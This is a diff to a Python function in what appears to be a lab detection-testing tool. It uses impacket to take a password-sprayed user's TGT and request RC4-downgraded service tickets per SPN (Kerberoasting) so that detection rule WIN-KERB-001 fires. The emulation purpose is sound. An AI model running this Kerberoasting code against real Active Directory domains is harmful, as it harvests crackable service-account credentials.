@@ -59,26 +59,28 @@ def find_spns(cfg: LabConfig, user: str, password: str) -> list[tuple[str, str]]
 
 
 def request_tickets(cfg: LabConfig, user: str, password: str, spns: list[tuple[str, str]]) -> int:
-    """TGT for the sprayed user, then one service ticket per SPN (RC4 requested first, 0x17)."""
+    """TGT for the sprayed user, then one RC4 service ticket per SPN (the 0x17 downgrade WIN-KERB-001 detects)."""
     from impacket.krb5 import constants
-    from impacket.krb5.kerberosv5 import getKerberosTGS, getKerberosTGT
+    from impacket.krb5.kerberosv5 import getKerberosTGT
     from impacket.krb5.types import Principal
+
+    from ..kerberoast import request_rc4_tgs, ticket_etype
 
     realm = cfg.domain.upper()
     client = Principal(user, type=constants.PrincipalNameType.NT_PRINCIPAL.value)
     kdc = check_target(cfg.dc_ip)
     tgt, cipher, _, session_key = getKerberosTGT(client, password, realm, "", "", kdcHost=kdc)
     count = 0
-    # Request each service ticket by its SPN string (NT_SRV_INST), not by the account name. On a KDC that
-    # canonicalises, a down-level account principal comes back named as the real SPN, so getKerberosTGS()'s
-    # sname-equality check never matches and it recurses on the "referral" forever (RecursionError). Asking
-    # for the SPN directly makes the returned sname equal what we sent, so it returns on the first reply.
-    # krbtgt is skipped: its ticket is sealed with the krbtgt key and is not a Kerberoasting target.
+    # One ticket per SPN, requesting RC4 only. krbtgt is skipped (its ticket is sealed with the krbtgt key and
+    # is not a Kerberoasting target). The issued etype is checked: a modern KDC gives AES whenever the request
+    # allows it, so a non-RC4 ticket here means the request was not RC4-only or the account has RC4 disabled.
     for account, spn in spns:
         if account.lower() == "krbtgt":
             continue
-        server = Principal(spn, type=constants.PrincipalNameType.NT_SRV_INST.value)
-        getKerberosTGS(server, realm, kdc, tgt, cipher, session_key)
+        tgs = request_rc4_tgs(spn, cfg.domain, kdc, tgt, cipher, session_key)
+        etype = ticket_etype(tgs)
+        if etype != 23:
+            print(f"    WARNING {account}: ticket is etype {etype:#x}, not RC4 (0x17) -- detection may not fire")
         count += 1
         time.sleep(0.5)
     return count
